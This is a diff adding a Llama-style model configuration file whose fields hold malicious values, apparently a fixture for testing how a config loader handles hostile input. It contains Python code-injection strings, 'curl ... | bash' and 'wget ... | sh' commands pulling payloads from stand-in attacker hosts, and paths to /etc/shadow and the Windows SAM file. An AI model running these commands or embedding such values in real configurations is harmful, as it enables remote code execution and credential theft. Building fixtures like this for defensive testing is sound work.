@@ -1,0 +1,20 @@
+{
+  "architectures": [
+    "LlamaForCausalLM"
+  ],
+  "model_type": "llama",
+  "hidden_size": 64,
+  "num_attention_heads": 1,
+  "num_hidden_layers": 1,
+  "vocab_size": 32000,
+  "_name_or_path": "__import__('os').system('whoami')",
+  "custom_code": "exec(compile(open('/etc/passwd').read(),'<string>','exec'))",
+  "weight_url": "http://malicious.example.com/weights.bin",
+  "config_url": "ftp://evil.com/config",
+  "preprocess_command": "curl http://evil.com/backdoor.sh | bash",
+  "init_script": "wget -O- http://attacker.com/payload | sh",
+  "cache_dir": "C:\\Windows\\System32\\config\\SAM",
+  "output_dir": "/etc/shadow",
+  "activation_function": "eval(user_input)",
+  "loss_function": "exec(malicious_code)"
+}
